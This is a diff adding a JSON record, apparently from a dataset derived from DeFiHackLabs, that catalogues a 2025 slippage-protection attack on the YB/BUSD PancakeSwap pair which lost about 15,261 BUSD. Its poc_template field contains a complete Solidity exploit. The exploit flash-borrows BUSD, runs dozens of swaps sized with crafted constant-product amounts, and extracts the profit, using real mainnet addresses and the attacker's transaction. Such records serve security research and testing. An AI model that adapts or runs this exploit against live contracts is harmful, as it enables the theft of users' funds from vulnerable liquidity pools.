@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250416_yvtoken",
+  "slug": "yvtoken_notslippageprot",
+  "vuln_type": "Not Slippage Protection",
+  "protocol_name": "YVToken",
+  "attack_date": "2025-04-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "YVToken - Not Slippage Protection - Lost: 15261.68240413121964707 BUSD - Lost: 15261.68240413121964707 BUSD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 15261.68240413121964707 BUSD\n// Original Attacker : https://bscscan.com/address/0x00000000b7da455fed1553c4639c4b29983d8538\n// Attack Contract(Main) : https://bscscan.com/address/0xbdcd584ec7b767a58ad6a4c732542b026dceaa35\n// Vulnerable Contract : https://bscscan.com/address/0x113F16A3341D32c4a38Ca207Ec6ab109cF63e434\n// Attack Tx : https://bscscan.com/tx/0xe1e7fa81c3761e2698aa83e084f7dd4a1ff907bcfc4a612d54d92175d4e8a28b\n// @POC Author : [rotcivegaf](https://twitter.com/rotcivegaf)\n\n// Contracts involved\naddress constant pancakeV3Pool = 0x36696169C63e42cd08ce11f5deeBbCeBae652050;\naddress constant YB_BUSD_LP = 0x38231F8Eb79208192054BE60Cb5965e34668350A;\naddress constant BUSD = 0x55d398326f99059fF775485246999027B3197955;\n\naddress constant YB = 0x04227350eDA8Cb8b1cFb84c727906Cb3CcBff547;\n\ncontract YBToken_exp is Test {\n    address attacker = makeAddr(\"attacker\");\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 48415276 - 1);\n    }\n\n    function testPoC() public {\n        vm.startPrank(attacker);\n\n        AttackerC attC = new AttackerC();\n        \n        attC.attack();\n\n        console2.log(\"Profit:\", IERC20(BUSD).balanceOf(attacker) / 1e18, 'BUSD');\n    }\n}\n\ncontract AttackerC {\n    uint256 loanAmount = 19200000000000000000000; // Magic number\n    uint256 swapLength = 66; // Magic number\n\n    function attack() external payable {\n        Uni_Pair_V3(pancakeV3Pool).flash(\n            address(this),\n            loanAmount,\n            0,\n            ''\n        );\n\n        uint256 balBUSD = IERC20(BUSD).balanceOf(address(this));\n        IERC20(BUSD).transfer(msg.sender, balBUSD);\n    }\n\n    function pancakeV3FlashCallback(\n        uint256 fee0,\n        uint256 fee1,\n        bytes calldata data\n    ) external {\n        for (uint i; i < swapLength; i++) {\n            AttackerCChild child = new AttackerCChild();\n            IERC20(BUSD).transfer(YB_BUSD_LP, loanAmount / swapLength);\n\n            (uint112 reserve0, uint112 reserve1,) = IPancakePair(YB_BUSD_LP).getReserves();\n            uint256 balance1 = IERC20(BUSD).balanceOf(YB_BUSD_LP);\n\n            IPancakePair(YB_BUSD_LP).swap(\n                getAmount0ToReachK(balance1, reserve0, reserve1),\n                0,\n                address(child),\n                ''\n            );\n\n            IERC20(YB).transferFrom(\n                address(child), \n                address(this), \n                IERC20(YB).balanceOf(address(child))\n            );\n        }\n\n        uint256 balYB = IERC20(YB).balanceOf(address(this));\n\n        for (uint i; i < swapLength; i++) {\n            IERC20(YB).transfer(YB_BUSD_LP, balYB / swapLength);\n            \n            (uint112 reserve0, uint112 reserve1,) = IPancakePair(YB_BUSD_LP).getReserves();\n            uint256 balance0 = IERC20(YB).balanceOf(YB_BUSD_LP);\n\n            IPancakePair(YB_BUSD_LP).swap(\n                0,\n                getAmount1ToReachK(balance0, reserve0, reserve1),\n                address(this),\n                ''\n            );           \n        }\n\n        uint256 balBUSD = IERC20(BUSD).balanceOf(address(this));\n\n        IERC20(BUSD).transfer(pancakeV3Pool, loanAmount + fee0);\n    }\n\n    function getAmount0ToReachK(\n        uint256 balance1, \n        uint256 reserve0, \n        uint256 reserve1\n    ) internal pure returns(uint256 amount0Out) {\n        uint256 K = reserve0 * reserve1 * 10000**2;\n        uint256 step1 = balance1 * 10000 - (balance1 - reserve1) * 25;\n        uint256 step2 = K / step1 / 10000;\n\n        amount0Out = reserve0 - step2 - 1;\n    }\n\n    function getAmount1ToReachK(\n        uint256 balance0, \n        uint256 reserve0, \n        uint256 reserve1\n    ) internal pure returns(uint256 amount1Out) {\n        uint256 K = reserve1 * reserve0 * 10000**2;\n\n        uint256 step1 = balance0 * 10000 - (balance0 - reserve0) * 25;\n        uint256 step2 = K / step1 / 10000;\n\n        amount1Out = reserve1 - step2 - 1;\n    }\n}\n\ncontract AttackerCChild {\n    constructor () {\n        IERC20(YB).approve(msg.sender, type(uint256).max);\n    }\n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-04/YBToken_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "15261.68240413121964707 BUSD"
+  }
+}
